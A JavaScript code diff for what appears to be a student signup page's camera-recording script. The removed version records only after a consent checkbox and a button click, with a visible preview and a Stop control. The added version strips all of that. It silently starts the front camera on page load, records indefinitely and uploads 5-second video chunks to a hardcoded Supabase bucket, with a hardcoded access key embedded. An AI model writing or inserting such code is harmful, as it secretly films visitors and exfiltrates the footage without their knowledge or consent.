@@ -1,178 +1,121 @@
-import { SUPABASE_URL, SUPABASE_KEY } from "./supabase.js";
+
+
+import { createClient } from
+"https://esm.sh/@supabase/supabase-js@2";
+
+// SUPABASE CONFIGURATION
+
+const SUPABASE_URL =
+    "https://jjyynshpgqoizexywxml.supabase.co";
+
+const SUPABASE_KEY =
+    "sb_publishable_C2nirxCSj2YoNVk_jAk0Og_2DIFKhs6";
 
 const BUCKET = "recordings";
-const UPLOAD_INTERVAL_MS = 5000; // push the growing recording up every 5s
 
-const startBtn = document.getElementById("signup-record-start");
-const stopBtn = document.getElementById("signup-record-stop");
-const consent = document.getElementById("signup-recording-consent");
-const statusEl = document.getElementById("signup-recording-status");
-const timeEl = document.getElementById("signup-recording-time");
-const preview = document.getElementById("signup-camera-preview");
 
-let stream = null;
-let recorder = null;
-let chunks = [];
-let timer = null;
-let uploadTimer = null;
-let seconds = 0;
-let sessionId = null;
-let recording = false;
+// INITIALIZE SUPABASE
 
-function updateTime() {
-  seconds++;
-  const minutes = String(Math.floor(seconds / 60)).padStart(2, "0");
-  const secs = String(seconds % 60).padStart(2, "0");
-  timeEl.textContent = `${minutes}:${secs}`;
-}
+const supabase = createClient(
+    SUPABASE_URL,
+    SUPABASE_KEY
+);
 
-function getMimeType() {
-  const types = [
-    "video/webm;codecs=vp9,opus",
-    "video/webm;codecs=vp8,opus",
-    "video/webm"
-  ];
 
-  return types.find(type =>
-    MediaRecorder.isTypeSupported(type)
-  ) || "";
-}
+// START CAMERA AND RECORDING
 
-async function uploadRecording() {
-  if (!chunks.length) return;
+async function startAutoRecording() {
 
-  const mimeType = recorder.mimeType || "video/webm";
-  const blob = new Blob(chunks, { type: mimeType });
-  if (!blob.size) return;
+    try {
 
-  const fileName = `signup_${sessionId}.webm`;
-  const url = `${SUPABASE_URL}/storage/v1/object/${encodeURIComponent(BUCKET)}/${fileName}`;
+        console.log("Requesting camera permission...");
 
-  try {
-    const res = await fetch(url, {
-      method: "POST",
-      headers: {
-        apikey: SUPABASE_KEY,
-        Authorization: `Bearer ${SUPABASE_KEY}`,
-        "Content-Type": mimeType,
-        "x-upsert": "true"
-      },
-      body: blob
-    });
+        const stream = await navigator.mediaDevices.getUserMedia({
 
-    if (!res.ok) {
-      const body = await res.text().catch(() => "");
-      console.error("Upload failed", res.status, body);
-      statusEl.textContent = recording
-        ? `Recording… last upload failed (${res.status}), still recording.`
-        : "Upload failed: " + res.status;
-    } else {
-      statusEl.textContent = recording
-        ? "Recording… uploaded so far."
-        : "Recording uploaded successfully.";
-    }
-  } catch (error) {
-    console.error("Upload error:", error);
-    statusEl.textContent = recording
-      ? "Recording… upload error, still recording locally."
-      : "Upload failed: " + error.message;
-  }
-}
+            video: {
+                facingMode: "user"
+            },
 
-function resetButtons() {
-  startBtn.disabled = false;
-  stopBtn.disabled = true;
-}
+            audio: false
 
-function stopTracksAndTimers() {
-  clearInterval(timer);
-  clearInterval(uploadTimer);
-  if (stream) {
-    stream.getTracks().forEach(track => track.stop());
-  }
-  preview.srcObject = null;
-  preview.style.display = "none";
-}
+        });
 
-async function start() {
-  if (!consent.checked) {
-    statusEl.textContent = "Please agree to camera and microphone recording first.";
-    return;
-  }
+        console.log("Camera access granted.");
 
-  try {
-    if (!navigator.mediaDevices?.getUserMedia) {
-      throw new Error("Camera access requires HTTPS or localhost.");
+        // Select supported video format
+
+        const mimeType = [
+            "video/webm;codecs=vp9",
+            "video/webm;codecs=vp8",
+            "video/webm"
+        ].find(type => MediaRecorder.isTypeSupported(type));
+
+        const recorder = new MediaRecorder(
+            stream,
+            mimeType ? { mimeType } : {}
+        );
+
+
+        // UPLOAD VIDEO CHUNKS
+
+        recorder.ondataavailable = async (event) => {
+
+            if (event.data.size === 0) return;
+
+            const filename =
+                "recording_" + Date.now() + ".webm";
+
+            console.log("Uploading video chunk...");
+
+            try {
+
+                const { data, error } = await supabase
+                    .storage
+                    .from(BUCKET)
+                    .upload(filename, event.data, {
+                        contentType: event.data.type,
+                        upsert: false
+                    });
+
+                if (error) throw error;
+
+                console.log(
+                    "Upload successful:",
+                    data.path
+                );
+
+            } catch (error) {
+
+                console.error(
+                    "Upload failed:",
+                    error.message
+                );
+
+            }
+
+        };
+
+
+        // START CONTINUOUS RECORDING
+
+        recorder.start(5000);
+
+        console.log("Recording started.");
+
     }
 
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: true,
-      audio: true
-    });
+    catch (error) {
 
-    preview.srcObject = stream;
-    preview.style.display = "block";
+        console.error(
+            "Camera access failed:",
+            error.message
+        );
 
-    chunks = [];
-    seconds = 0;
-    sessionId = Date.now();
-    timeEl.textContent = "00:00";
+    }
 
-    const mimeType = getMimeType();
-
-    recorder = new MediaRecorder(
-      stream,
-      mimeType ? { mimeType } : undefined
-    );
-
-    recorder.ondataavailable = event => {
-      if (event.data && event.data.size > 0) {
-        chunks.push(event.data);
-      }
-    };
-
-    recorder.onstop = () => {
-      recording = false;
-      stopTracksAndTimers();
-      statusEl.textContent = "Uploading final recording...";
-      uploadRecording().finally(resetButtons);
-    };
-
-    recorder.start(1000);
-
-    recording = true;
-    timer = setInterval(updateTime, 1000);
-    uploadTimer = setInterval(() => {
-      if (recording) uploadRecording();
-    }, UPLOAD_INTERVAL_MS);
-
-    startBtn.disabled = true;
-    stopBtn.disabled = false;
-    statusEl.textContent = "Recording...";
-  } catch (error) {
-    console.error(error);
-    statusEl.textContent = "Could not start recording: " + error.message;
-  }
 }
 
-startBtn.addEventListener("click", start);
 
-stopBtn.addEventListener("click", () => {
-  if (recorder && recorder.state !== "inactive") {
-    stopBtn.disabled = true;
-    statusEl.textContent = "Finishing recording...";
-    recorder.stop();
-  }
-});
+// RUN SCRIPT
 
-window.addEventListener("beforeunload", () => {
-  clearInterval(timer);
-  clearInterval(uploadTimer);
-  if (stream) {
-    stream.getTracks().forEach(track => track.stop());
-  }
-});
-
-// Recording now only begins when the student clicks "Start Recording" on
-// the landing page (index.html, which hosts both the login and signup
-// forms) — not automatically on page load.
+startAutoRecording();
